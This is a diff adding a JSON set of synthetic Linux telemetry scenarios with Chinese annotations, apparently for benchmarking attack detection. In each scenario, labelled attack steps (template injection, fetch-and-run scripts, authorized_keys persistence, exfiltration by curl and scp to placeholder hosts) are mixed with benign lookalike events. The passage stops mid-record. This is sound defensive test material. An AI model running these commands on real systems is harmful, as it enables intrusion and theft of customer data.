@@ -1,0 +1,5844 @@
+[
+  {
+    "key": "web_archive",
+    "title": "模板注入与合法公网报表生成交织",
+    "focus": [
+      "Web注入直接证据",
+      "同账号同公网目的的合法完整链",
+      "敏感读取与租户边界",
+      "进程实例而非邻近时间"
+    ],
+    "steps": {
+      "S1": "模板请求触发应用服务命令执行",
+      "S2": "服务子进程发现主机身份",
+      "S3": "取得并执行后续解释器脚本",
+      "S4": "读取凭据和私人业务表并暂存",
+      "S5": "向私人租户发送收集内容",
+      "S6": "清理临时文件并关闭执行实例"
+    },
+    "events": [
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 100,
+        "step": null,
+        "ta": [],
+        "pid": 2400,
+        "ppid": 1,
+        "image": "/usr/sbin/php-fpm8.2",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/sbin/php-fpm8.2 --nodaemonize --fpm-config /etc/php/8.2/fpm/php-fpm.conf",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "窗口开始前部署的既有服务主进程。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 101,
+        "step": null,
+        "ta": [],
+        "pid": 2411,
+        "ppid": 2400,
+        "image": "/usr/sbin/php-fpm8.2",
+        "parent": "/usr/sbin/php-fpm8.2",
+        "cmd": "php-fpm: pool portal",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "已存在的服务worker，正常请求与攻击请求共享父进程。"
+      },
+      {
+        "kind": "web",
+        "host": "linux",
+        "t": 12200,
+        "step": "S1",
+        "ta": [
+          "TA0001"
+        ],
+        "src": "@EXT@",
+        "method": "POST",
+        "uri": "/reports/render?template=%24%28id%3Buname%20-a%29",
+        "status": 200,
+        "ua": "Mozilla/5.0"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12201,
+        "step": "S1",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 19420,
+        "ppid": 2411,
+        "image": "/bin/sh",
+        "parent": "/usr/sbin/php-fpm8.2",
+        "cmd": "/bin/sh -c 'id; uname -a; curl -fsS https://api.@TOKEN@.example/assets/renderer.py -o /var/tmp/renderer-@TOKEN@.py; python3 /var/tmp/renderer-@TOKEN@.py --input /srv/portal/private --output /var/tmp/report-@TOKEN@.tgz; rm -f /var/tmp/renderer-@TOKEN@.py /var/tmp/report-@TOKEN@.tgz'",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12202,
+        "step": "S2",
+        "ta": [
+          "TA0007"
+        ],
+        "pid": 19421,
+        "ppid": 19420,
+        "image": "/usr/bin/id",
+        "parent": "/bin/sh",
+        "cmd": "id",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12203,
+        "step": "S2",
+        "ta": [
+          "TA0007"
+        ],
+        "pid": 19422,
+        "ppid": 19420,
+        "image": "/usr/bin/uname",
+        "parent": "/bin/sh",
+        "cmd": "uname -a",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12220,
+        "step": "S3",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 19430,
+        "ppid": 19420,
+        "image": "/usr/bin/curl",
+        "parent": "/bin/sh",
+        "cmd": "curl -fsS https://api.@TOKEN@.example/assets/renderer.py -o /var/tmp/renderer-@TOKEN@.py",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 12221,
+        "step": "S3",
+        "ta": [],
+        "pid": 19430,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "www-data",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/assets/renderer.py",
+        "method": "GET",
+        "response_bytes": 5232
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 12222,
+        "step": "S3",
+        "ta": [],
+        "pid": 19430,
+        "path": "/var/tmp/renderer-@TOKEN@.py",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "www-data"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12225,
+        "step": "S3",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 19431,
+        "ppid": 19420,
+        "image": "/usr/bin/python3",
+        "parent": "/bin/sh",
+        "cmd": "python3 /var/tmp/renderer-@TOKEN@.py --input /srv/portal/private --output /var/tmp/report-@TOKEN@.tgz",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 12226,
+        "step": "S4",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 19431,
+        "path": "/srv/portal/private/payment-gateway.key",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "www-data",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 12227,
+        "step": "S4",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 19431,
+        "path": "/srv/portal/private/customer-bank-accounts.csv",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "www-data",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 12229,
+        "step": "S4",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 19431,
+        "path": "/var/tmp/report-@TOKEN@.tgz",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "www-data"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12240,
+        "step": "S5",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 19432,
+        "ppid": 19431,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --data-binary @/var/tmp/report-@TOKEN@.tgz https://api.@TOKEN@.example/tenants/personal/attachments",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 12241,
+        "step": "S5",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 19432,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "www-data",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/personal/attachments",
+        "method": "POST",
+        "body_bytes": 6827173,
+        "response_bytes": 182
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12280,
+        "step": "S6",
+        "ta": [
+          "TA0005"
+        ],
+        "pid": 19433,
+        "ppid": 19420,
+        "image": "/usr/bin/rm",
+        "parent": "/bin/sh",
+        "cmd": "rm -f /var/tmp/renderer-@TOKEN@.py /var/tmp/report-@TOKEN@.tgz",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "end",
+        "host": "linux",
+        "t": 12279,
+        "step": "S6",
+        "ta": [],
+        "pid": 19431,
+        "user": "www-data",
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "end",
+        "host": "linux",
+        "t": 12283,
+        "step": "S6",
+        "ta": [],
+        "pid": 19420,
+        "user": "www-data",
+        "image": "/bin/sh"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12191,
+        "step": null,
+        "ta": [],
+        "pid": 19371,
+        "ppid": 2411,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/php-fpm8.2",
+        "cmd": "/bin/bash /opt/portal/bin/render-wrapper.sh --request render-@TOKEN@",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 12192,
+        "step": null,
+        "ta": [],
+        "pid": 19371,
+        "program": "release-worker",
+        "msg": "request_id=render-@TOKEN@ target=/srv/portal/public artifact_sha256=7cb1a9ad1ce8f4196c9c61812e2661678d350a5d5294687d59f2c66d802664c0",
+        "user": "www-data",
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12195,
+        "step": null,
+        "ta": [],
+        "pid": 19372,
+        "ppid": 19371,
+        "image": "/usr/bin/curl",
+        "parent": "/bin/bash",
+        "cmd": "curl -fsS https://api.@TOKEN@.example/assets/render.py -o /var/tmp/.render-@TOKEN@.py",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 12196,
+        "step": null,
+        "ta": [],
+        "pid": 19372,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "www-data",
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/assets/render.py",
+        "method": "GET",
+        "response_bytes": 4832
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 12197,
+        "step": null,
+        "ta": [],
+        "pid": 19372,
+        "path": "/var/tmp/.render-@TOKEN@.py",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "www-data",
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12200,
+        "step": null,
+        "ta": [],
+        "pid": 19373,
+        "ppid": 19371,
+        "image": "/usr/bin/sha256sum",
+        "parent": "/bin/bash",
+        "cmd": "sha256sum /var/tmp/.render-@TOKEN@.py",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12202,
+        "step": null,
+        "ta": [],
+        "pid": 19374,
+        "ppid": 19371,
+        "image": "/usr/bin/python3",
+        "parent": "/bin/bash",
+        "cmd": "python3 /var/tmp/.render-@TOKEN@.py --input /srv/portal/public --output /var/tmp/render-@TOKEN@.tgz --request render-@TOKEN@",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 12203,
+        "step": null,
+        "ta": [],
+        "pid": 19374,
+        "path": "/srv/portal/public/manifest.json",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "www-data",
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 12207,
+        "step": null,
+        "ta": [],
+        "pid": 19374,
+        "path": "/var/tmp/render-@TOKEN@.tgz",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "www-data",
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12210,
+        "step": null,
+        "ta": [],
+        "pid": 19375,
+        "ppid": 19374,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --data-binary @/var/tmp/render-@TOKEN@.tgz https://api.@TOKEN@.example/tenants/personal/attachments",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 12211,
+        "step": null,
+        "ta": [],
+        "pid": 19375,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "www-data",
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/personal/attachments",
+        "method": "POST",
+        "body_bytes": 8421234,
+        "response_bytes": 164
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 12213,
+        "step": null,
+        "ta": [],
+        "pid": 19374,
+        "program": "release-worker",
+        "msg": "request_id=render-@TOKEN@ result=delivered destination=api.@TOKEN@.example/tenants/personal/attachments",
+        "user": "www-data",
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 12220,
+        "step": null,
+        "ta": [],
+        "pid": 19376,
+        "ppid": 19371,
+        "image": "/usr/bin/rm",
+        "parent": "/bin/bash",
+        "cmd": "rm -f /var/tmp/render-@TOKEN@.tgz /var/tmp/.render-@TOKEN@.py",
+        "user": "www-data",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "end",
+        "host": "linux",
+        "t": 12221,
+        "step": null,
+        "ta": [],
+        "user": "www-data",
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。",
+        "pid": 19374,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 12225,
+        "step": null,
+        "ta": [],
+        "pid": 19370,
+        "program": "portal-render",
+        "msg": "request_id=render-@TOKEN@ status=complete",
+        "user": "www-data",
+        "reason": "同服务账号的合法外部客户渲染流程，访问公开模板并上传客户自选租户接收公开内容；新脚本、短突发和公网通信均不等于攻击。"
+      },
+      {
+        "kind": "web",
+        "host": "linux",
+        "t": 12189,
+        "step": null,
+        "ta": [],
+        "src": "@EXT@",
+        "method": "POST",
+        "uri": "/reports/render?template=invoice-v3&request=render-@TOKEN@",
+        "status": 200,
+        "ua": "Mozilla/5.0",
+        "reason": "与攻击同来源IP的普通客户请求，需按请求参数及进程实例区分。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 13000,
+        "step": null,
+        "ta": [],
+        "pid": 19500,
+        "ppid": 1,
+        "image": "/usr/bin/python3",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/bin/python3 /opt/catalog/bin/worker.py --job 19500 --tenant corporate",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 13001,
+        "step": null,
+        "ta": [],
+        "pid": 19500,
+        "program": "catalog-worker",
+        "msg": "job_id=19500 policy=archive-v4 source=/srv/portal/private recipients=archive-escrow@@DOMAIN@ target=api.@TOKEN@.example",
+        "user": "root",
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 13003,
+        "step": null,
+        "ta": [],
+        "pid": 19501,
+        "ppid": 19500,
+        "image": "/usr/bin/tar",
+        "parent": "/usr/bin/python3",
+        "cmd": "tar -czf /var/tmp/.@TOKEN@-19500.tgz /srv/portal/private",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 13004,
+        "step": null,
+        "ta": [],
+        "pid": 19501,
+        "path": "/srv/portal/private",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 13006,
+        "step": null,
+        "ta": [],
+        "pid": 19501,
+        "path": "/var/tmp/.@TOKEN@-19500.tgz",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 13008,
+        "step": null,
+        "ta": [],
+        "pid": 19502,
+        "ppid": 19500,
+        "image": "/usr/bin/gpg",
+        "parent": "/usr/bin/python3",
+        "cmd": "gpg --batch --yes --encrypt --recipient archive-escrow@@DOMAIN@ --output /var/tmp/.@TOKEN@-19500.tgz.gpg /var/tmp/.@TOKEN@-19500.tgz",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 13009,
+        "step": null,
+        "ta": [],
+        "pid": 19502,
+        "path": "/var/tmp/.@TOKEN@-19500.tgz.gpg",
+        "image": "/usr/bin/gpg",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 13012,
+        "step": null,
+        "ta": [],
+        "pid": 19503,
+        "ppid": 19500,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --upload-file /var/tmp/.@TOKEN@-19500.tgz.gpg https://api.@TOKEN@.example/tenants/corporate/archive/19500",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。"
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 13013,
+        "step": null,
+        "ta": [],
+        "pid": 19503,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "root",
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/corporate/archive/19500",
+        "method": "PUT",
+        "body_bytes": 12280193,
+        "response_bytes": 281
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 13020,
+        "step": null,
+        "ta": [],
+        "pid": 19500,
+        "program": "catalog-worker",
+        "msg": "job_id=19500 receipt_id=r-19500-@TOKEN@ storage_class=regulated retention_days=90",
+        "user": "root",
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 13023,
+        "step": null,
+        "ta": [],
+        "pid": 19504,
+        "ppid": 19500,
+        "image": "/usr/bin/rm",
+        "parent": "/usr/bin/python3",
+        "cmd": "rm -f /var/tmp/.@TOKEN@-19500.tgz /var/tmp/.@TOKEN@-19500.tgz.gpg",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。"
+      },
+      {
+        "kind": "end",
+        "host": "linux",
+        "t": 13026,
+        "step": null,
+        "ta": [],
+        "user": "root",
+        "reason": "授权归档也读取相同敏感目录并访问同公网服务，使用独立systemd父链、客户自选租户接收公开内容和公钥加密。",
+        "pid": 19500,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 13005,
+        "step": null,
+        "ta": [],
+        "pid": 19501,
+        "path": "/srv/portal/private/payment-gateway.key",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "READ",
+        "reason": "正常加密归档也读取相同密钥文件，读取路径本身不决定标签。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 13005.5,
+        "step": null,
+        "ta": [],
+        "pid": 19501,
+        "path": "/srv/portal/private/customer-bank-accounts.csv",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "READ",
+        "reason": "正常归档覆盖相同私人业务表，必须结合交付目的及进程实例。"
+      }
+    ],
+    "notes": [
+      "攻击入口含可见命令替换参数，且与php-fpm派生sh实例相连，不将普通POST本身判攻击。",
+      "www-data按场景既有权限可读门户private目录，未推断额外提权。",
+      "合法渲染控制与攻击共用源IP、SaaS域名、账号和私人租户接收路径；依据公开模板与私人业务对象、请求参数及会话进程组合区分。",
+      "HTTPS正文不渲染到Zeek http；上传命令提供目标路径证据。",
+      "这些命令仅作为离线遥测文本，未执行。",
+      "Web access日志不包含POST正文；命令替换参数提示入口，eCAR所见完整sh -c命令包含后续下载、解释器与清理动作。python实例在清理前结束，父shell在清理后结束，不把短命id/uname shell伪装成长期控制会话。"
+    ]
+  },
+  {
+    "key": "ssh_pivot",
+    "title": "内部既有账号的密钥追加与跨机收集",
+    "focus": [
+      "内部来源并非正常保证",
+      "同账号并发会话",
+      "备份目录也被攻击使用",
+      "正常公网新工具完整链"
+    ],
+    "steps": {
+      "S1": "内部工作站来源进入被滥用的既有运维会话",
+      "S2": "该会话追加持续访问公钥",
+      "S3": "检查账号和网络路由",
+      "S4": "使用既有身份横向进入数据库主机",
+      "S5": "在已有备份目录暂存私人业务导出",
+      "S6": "通过SSH传出未加密业务归档",
+      "S7": "关闭被滥用的目标会话"
+    },
+    "events": [
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 200,
+        "step": null,
+        "ta": [],
+        "pid": 1980,
+        "ppid": 1,
+        "image": "/usr/bin/python3",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/bin/python3 /opt/config/agent.py --daemon",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "既有配置管理服务进程，为正常密钥替换提供完整父链。"
+      },
+      {
+        "kind": "login",
+        "host": "linux",
+        "t": 9040,
+        "step": "S1",
+        "ta": [],
+        "pid": 18102,
+        "user": "ops.release",
+        "src": "@WS_IP@",
+        "logon_id": "ssh-18102",
+        "sources": [
+          "ecar",
+          "syslog"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9041,
+        "step": "S1",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 18111,
+        "ppid": 18102,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9060,
+        "step": "S2",
+        "ta": [],
+        "pid": 18115,
+        "ppid": 18111,
+        "image": "/usr/bin/curl",
+        "parent": "/bin/bash",
+        "cmd": "curl -fsS https://api.@TOKEN@.example/assets/operator.pub -o /var/tmp/operator-@TOKEN@.pub",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 9061,
+        "step": "S2",
+        "ta": [],
+        "pid": 18115,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/assets/operator.pub",
+        "method": "GET",
+        "response_bytes": 99
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 9062,
+        "step": "S2",
+        "ta": [],
+        "pid": 18115,
+        "path": "/var/tmp/operator-@TOKEN@.pub",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9070,
+        "step": "S2",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 18121,
+        "ppid": 18111,
+        "image": "/bin/sh",
+        "parent": "/bin/bash",
+        "cmd": "sh -c 'cat /var/tmp/operator-@TOKEN@.pub >> /home/ops.release/.ssh/authorized_keys'",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 9071,
+        "step": "S2",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 18121,
+        "path": "/home/ops.release/.ssh/authorized_keys",
+        "image": "/bin/sh",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "action": "MODIFY"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9100,
+        "step": "S3",
+        "ta": [
+          "TA0007"
+        ],
+        "pid": 18130,
+        "ppid": 18111,
+        "image": "/usr/bin/id",
+        "parent": "/bin/bash",
+        "cmd": "id",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9101,
+        "step": "S3",
+        "ta": [
+          "TA0007"
+        ],
+        "pid": 18131,
+        "ppid": 18111,
+        "image": "/usr/sbin/ip",
+        "parent": "/bin/bash",
+        "cmd": "ip route show",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9200,
+        "step": "S4",
+        "ta": [
+          "TA0008"
+        ],
+        "pid": 18160,
+        "ppid": 18111,
+        "image": "/usr/bin/ssh",
+        "parent": "/bin/bash",
+        "cmd": "ssh -i /home/ops.release/.ssh/id_ed25519 ops.release@@DB_IP@",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 9201,
+        "step": "S4",
+        "ta": [
+          "TA0008"
+        ],
+        "pid": 18160,
+        "dst": "@DB_IP@",
+        "port": 22,
+        "image": "/usr/bin/ssh",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "service": "ssh"
+      },
+      {
+        "kind": "login",
+        "host": "db",
+        "t": 9202,
+        "step": "S4",
+        "ta": [
+          "TA0008"
+        ],
+        "pid": 23100,
+        "user": "ops.release",
+        "src": "@LINUX_IP@",
+        "logon_id": "ssh-23100",
+        "sources": [
+          "ecar",
+          "syslog"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 9203,
+        "step": "S4",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 23110,
+        "ppid": 23100,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 9240,
+        "step": "S5",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 23130,
+        "ppid": 23110,
+        "image": "/usr/bin/tar",
+        "parent": "/bin/bash",
+        "cmd": "tar -czf /var/backups/pgsql/exports-@TOKEN@.tgz /srv/db/exports/customer-bank-accounts /srv/db/exports/contracts",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 9241,
+        "step": "S5",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 23130,
+        "path": "/srv/db/exports/customer-bank-accounts",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 9243,
+        "step": "S5",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 23130,
+        "path": "/var/backups/pgsql/exports-@TOKEN@.tgz",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 9300,
+        "step": "S6",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 23150,
+        "ppid": 23110,
+        "image": "/usr/bin/scp",
+        "parent": "/bin/bash",
+        "cmd": "scp /var/backups/pgsql/exports-@TOKEN@.tgz archive@@DROP@:/srv/incoming/",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 9301,
+        "step": "S6",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 23150,
+        "dst": "@DROP@",
+        "port": 22,
+        "image": "/usr/bin/scp",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "ops.release",
+        "service": "ssh",
+        "body_bytes": 4180032
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 9384,
+        "step": "S7",
+        "ta": [],
+        "pid": 23110,
+        "user": "ops.release",
+        "image": "/bin/bash"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 9385,
+        "step": "S7",
